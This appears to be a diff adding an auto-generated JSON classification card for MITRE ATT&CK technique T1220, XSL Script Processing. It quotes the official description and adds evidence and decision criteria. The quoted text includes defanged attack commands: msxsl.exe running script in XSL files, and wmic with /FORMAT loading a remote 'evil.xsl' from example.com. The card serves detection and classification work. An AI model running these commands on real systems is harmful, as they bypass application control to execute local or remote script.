@@ -1,0 +1,91 @@
+{
+  "technique_id": "T1220",
+  "technique_name": "XSL Script Processing",
+  "card_tier": "base",
+  "official_description": "Adversaries may bypass application control and obscure execution of code by embedding scripts inside XSL files. Extensible Stylesheet Language (XSL) files are commonly used to describe the processing and rendering of data within XML files. To support complex operations, the XSL standard includes support for embedded scripting in various languages. (Citation: Microsoft XSLT Script Mar 2017)\n\nAdversaries may abuse this functionality to execute arbitrary files while potentially bypassing application control. Similar to [Trusted Developer Utilities Proxy Execution](https://attack.mitre.org/techniques/T1127), the Microsoft common line transformation utility binary (msxsl.exe) (Citation: Microsoft msxsl.exe) can be installed and used to execute malicious JavaScript embedded within local or remote (URL referenced) XSL files. (Citation: Penetration Testing Lab MSXSL July 2017) Since msxsl.exe is not installed by default, an adversary will likely need to package it with dropped files. (Citation: Reaqta MSXSL Spearphishing MAR 2018) Msxsl.exe takes two main arguments, an XML source file and an XSL stylesheet. Since the XSL file is valid XML, the adversary may call the same XSL file twice. When using msxsl.exe adversaries may also give the XML/XSL files an arbitrary file extension.(Citation: XSL Bypass Mar 2019)\n\nCommand-line examples:(Citation: Penetration Testing Lab MSXSL July 2017)(Citation: XSL Bypass Mar 2019)\n\n* <code>msxsl.exe customers[.]xml script[.]xsl</code>\n* <code>msxsl.exe script[.]xsl script[.]xsl</code>\n* <code>msxsl.exe script[.]jpeg script[.]jpeg</code>\n\nAnother variation of this technique, dubbed “Squiblytwo”, involves using [Windows Management Instrumentation](https://attack.mitre.org/techniques/T1047) to invoke JScript or VBScript within an XSL file.(Citation: LOLBAS Wmic) This technique can also execute local/remote scripts and, similar to its [Regsvr32](https://attack.mitre.org/techniques/T1218/010)/ \"Squiblydoo\" counterpart, leverages a trusted, built-in Windows tool. Adversaries may abuse any alias in [Windows Management Instrumentation](https://attack.mitre.org/techniques/T1047) provided they utilize the /FORMAT switch.(Citation: XSL Bypass Mar 2019)\n\nCommand-line examples:(Citation: XSL Bypass Mar 2019)(Citation: LOLBAS Wmic)\n\n* Local File: <code>wmic process list /FORMAT:evil[.]xsl</code>\n* Remote File: <code>wmic os get /FORMAT:”https[:]//example[.]com/evil[.]xsl”</code>",
+  "core_behavior": "Adversaries may bypass application control and obscure execution of code by embedding scripts inside XSL files.",
+  "primary_objects": [
+    "Objects implicated by the official definition of T1220 (XSL Script Processing)"
+  ],
+  "key_conditions": [
+    {
+      "condition": "Adversaries may bypass application control and obscure execution of code by embedding scripts inside XSL files.",
+      "source_nature": "Explicit"
+    }
+  ],
+  "supporting_evidence": [
+    "Current-step evidence shows the behavior described in the official definition.",
+    "Observed results reflect the informational or operational objects in that definition (not merely tool keywords)."
+  ],
+  "insufficient_evidence": [
+    "Tool name, command keyword, or Phase-3 rationale alone.",
+    "Neighbor-step / historical notes without current-step execution evidence.",
+    "Semantic similarity to the technique name without matching the definition's primary behavior/object."
+  ],
+  "decision_conditions": [
+    {
+      "condition": "Adversaries may bypass application control and obscure execution of code by embedding scripts inside XSL files.",
+      "source_nature": "Explicit"
+    },
+    {
+      "condition": "Require current-step evidence aligned to this technique's own definition; do not import another technique's success criteria.",
+      "source_nature": "Project-specific"
+    }
+  ],
+  "source_basis": [
+    "MITRE ATT&CK Enterprise parent description for T1220 (techniques_parent.json)",
+    "Deterministic first-clause extraction + generic evidence hygiene (technique_base builder)"
+  ],
+  "review_status": "draft",
+  "notes": "Auto-generated base card. Prefer decision_cards overlay when present for boundary cases.",
+  "behavior_summary": "对手可将脚本嵌入 XSL 文件，以绕过应用程序控制并隐藏代码执行。",
+  "behavior_components": {
+    "actions": [
+      {
+        "value": "将脚本嵌入 XSL 文件",
+        "source_quote": "embedding scripts inside XSL files"
+      },
+      {
+        "value": "执行任意文件",
+        "source_quote": "execute arbitrary files"
+      },
+      {
+        "value": "使用 Windows Management Instrumentation 调用 XSL 文件中的 JScript 或 VBScript",
+        "source_quote": "using [Windows Management Instrumentation](https://attack.mitre.org/techniques/T1047) to invoke JScript or VBScript within an XSL file."
+      }
+    ],
+    "objects": [
+      {
+        "value": "XSL 文件",
+        "source_quote": "XSL files"
+      },
+      {
+        "value": "任意文件",
+        "source_quote": "arbitrary files"
+      },
+      {
+        "value": "JScript 或 VBScript",
+        "source_quote": "JScript or VBScript"
+      }
+    ],
+    "purpose": [
+      {
+        "value": "绕过应用程序控制并隐藏代码执行",
+        "source_quote": "bypass application control and obscure execution of code"
+      }
+    ]
+  },
+  "definition_constraints": [
+    {
+      "value": "使用 Windows Management Instrumentation 的任何别名时，必须使用 /FORMAT 开关。",
+      "source_quote": "Adversaries may abuse any alias in [Windows Management Instrumentation](https://attack.mitre.org/techniques/T1047) provided they utilize the /FORMAT switch."
+    }
+  ],
+  "generation_metadata": {
+    "method": "llm_assisted",
+    "model": "gpt-6.1-terra",
+    "source": "MITRE ATT&CK official description",
+    "enriched_at_utc": "2026-12-01T13:58:42.074887+00:00",
+    "builder": "_enrich_technique_base_llm.py"
+  }
+}
